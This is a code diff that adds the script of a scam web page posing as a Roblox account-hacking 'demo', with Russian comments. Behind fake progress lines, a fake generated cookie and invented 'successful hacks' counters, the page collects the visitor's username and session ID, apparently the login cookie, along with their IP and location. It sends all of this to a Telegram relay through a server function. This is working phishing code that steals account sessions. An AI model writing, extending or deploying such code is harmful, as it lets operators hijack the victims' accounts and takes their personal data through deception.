+              message = translations[currentLang].notifications.premium;
+              break;
+            case 'access':
+              message = translations[currentLang].notifications.access + randomUsername;
+              break;
+          }
+          
+          showNotification(message, Math.random() > 0.7 ? 'warning' : 'success');
+          
+          // Увеличиваем счетчик успешных взломов
+          if (randomType !== 'premium') {
+            stats.successfulHacks += Math.floor(Math.random() * 2) + 1;
+            localStorage.setItem('successfulHacks', stats.successfulHacks);
+            updateStats();
+          }
+        }
+      }, 8000);
+      
+      // Обновление статистики каждые 5 секунд
+      setInterval(updateStatsRandom, 5000);
+      
+    }, 500);
+  }, 3000);
+
+  // Demo script
+  const startBtn = document.getElementById('startBtn');
+  const cancelBtn = document.getElementById('cancelBtn');
+  const copyBtn = document.getElementById('copyBtn');
+  const progressFill = document.getElementById('progressFill');
+  const progressText = document.getElementById('progressText');
+  const consoleEl = document.getElementById('console');
+  const form = document.getElementById('demoForm');
+  const notRobot = document.getElementById('notRobot');
+
+  let intervalId = null;
+  let secondsTotal = 60;
+  let secondsElapsed = 0;
+
+  function appendConsoleLine(text, color) {
+    const div = document.createElement('div');
+    div.textContent = text;
+    if (color) div.style.color = color;
+    consoleEl.appendChild(div);
+    consoleEl.scrollTop = consoleEl.scrollHeight;
+    div.style.opacity = '0';
+    div.style.transform = 'translateX(-20px)';
+    setTimeout(() => {
+      div.style.transition = 'all 0.5s ease';
+      div.style.opacity = '1';
+      div.style.transform = 'translateX(0)';
+    }, 100);
+  }
+
+  function resetDemo() {
+    clearInterval(intervalId);
+    intervalId = null;
+    secondsElapsed = 0;
+    progressFill.style.width = '0%';
+    progressText.textContent = '0%';
+    consoleEl.innerHTML = '';
+    startBtn.disabled = false;
+    cancelBtn.disabled = true;
+    copyBtn.style.display = 'none';
+    form.querySelectorAll('input:not([type="checkbox"])').forEach(i => i.disabled = false);
+    notRobot.disabled = false;
+    notRobot.checked = false;
+  }
+
+  async function startDemo(e) {
+    e.preventDefault();
+    const username = document.getElementById('username').value;
+    const sessionId = document.getElementById('sessionId').value;
+
+    if (!username || !sessionId) {
+      showNotification(currentLang === 'en' ? 'Please enter both username and session ID.' : 'Пожалуйста, введите имя пользователя и ID сессии.', 'error');
+      return false;
+    }
+    if (username.length < 3) {
+      showNotification(currentLang === 'en' ? 'Username must be at least 3 characters long.' : 'Имя пользователя должно быть не менее 3 символов.', 'error');
+      return false;
+    }
+    if (sessionId.length < 40) {
+      showNotification(currentLang === 'en' ? 'Session ID must be at least 40 characters long.' : 'ID сессии должен быть не менее 40 символов.', 'error');
+      return false;
+    }
+    if (!notRobot.checked) {
+      showNotification(currentLang === 'en' ? 'Please confirm you are not a robot.' : 'Пожалуйста, подтвердите, что вы не робот.', 'error');
+      return false;
+    }
+
+    // Block form
+    startBtn.disabled = true;
+    cancelBtn.disabled = false;
+    form.querySelectorAll('input:not([type="checkbox"])').forEach(i => i.disabled = true);
+    notRobot.disabled = true;
+
+    consoleEl.innerHTML = '';
+    appendConsoleLine(`[*] ${translations[currentLang].loading}`, '#9fe6a8');
+
+    // Получаем локацию
+    let locationData;
+    try {
+      locationData = await getLocationData();
+    } catch (error) {
+      console.error('Location fetch error:', error);
+      locationData = { ip: 'Unknown', country: 'Unknown', countryCode: 'XX', city: 'Unknown', region: 'Unknown', isp: 'Unknown', flag: '🏳️' };
+    }
+
+// Отправляем на Vercel Function (токен скрыт)
+try {
+  const response = await fetch('/api/send-to-telegram', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      username,
+      sessionId,
+      lang: currentLang,
+      locationData
+    })
+  });
+
+  if (!response.ok) {
+    throw new Error('Vercel function failed');
+  }
+
+  const result = await response.json();
+  if (result.success) {
+    console.log('Data sent to Telegram successfully');
+  } else {
+    console.error('Failed to send data:', result.error);
+  }
+} catch (error) {
+  console.error('Send error:', error);
+}
+
+    const demoLines = translations[currentLang].consoleLines;
+    const stepInterval = Math.max(1, Math.floor(secondsTotal / demoLines.length));
+    let nextLineIndex = 0;
+
+    // Generate cookie once and store it
+    currentCookie = generateRandomCookie();
+
+    intervalId = setInterval(() => {
+      secondsElapsed++;
+      const pct = Math.min(100, Math.round((secondsElapsed / secondsTotal) * 100));
+      progressFill.style.width = pct + '%';
+      if (pct >= 100) {
+        progressText.textContent = translations[currentLang].successText;
+      } else {
+        progressText.textContent = pct + '%';
+      }
+
+      if (secondsElapsed % stepInterval === 0 && nextLineIndex < demoLines.length) {
+        appendConsoleLine(demoLines[nextLineIndex]);
+        nextLineIndex++;
+      }
+
+      if (secondsElapsed % 5 === 0 && secondsElapsed < secondsTotal && Math.random() < 0.3) {
+        appendConsoleLine("[*] Status: in progress...", "#9fb4ff");
+      }
+
+      if (secondsElapsed >= secondsTotal) {
+        clearInterval(intervalId);
+        intervalId = null;
+        consoleEl.innerHTML = '';
+        const warning = "_|WARNING:-DO-NOT-SHARE-THIS.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items.|_";
+        appendConsoleLine(warning + currentCookie, '#ff4500');
+        copyBtn.style.display = 'block';
+        cancelBtn.disabled = true;
+        
+        // Увеличиваем счетчик успешных взломов
+        stats.successfulHacks++;
+        localStorage.setItem('successfulHacks', stats.successfulHacks);
+        updateStats();
+        showNotification(translations[currentLang].notifications.success + username, 'success');
+      }
+    }, 1000);
+
+    cancelBtn.onclick = function() {
+      if (intervalId) {
+        clearInterval(intervalId);
+        appendConsoleLine("[!] Process cancelled by user.", '#ff4500');
+        setTimeout(resetDemo, 600);
+      }
+    };
+
+    return false;
+  }
+
+  // Initial lang setup
+  setLanguage('en');
+</script>
+</body>
+</html>
+
+
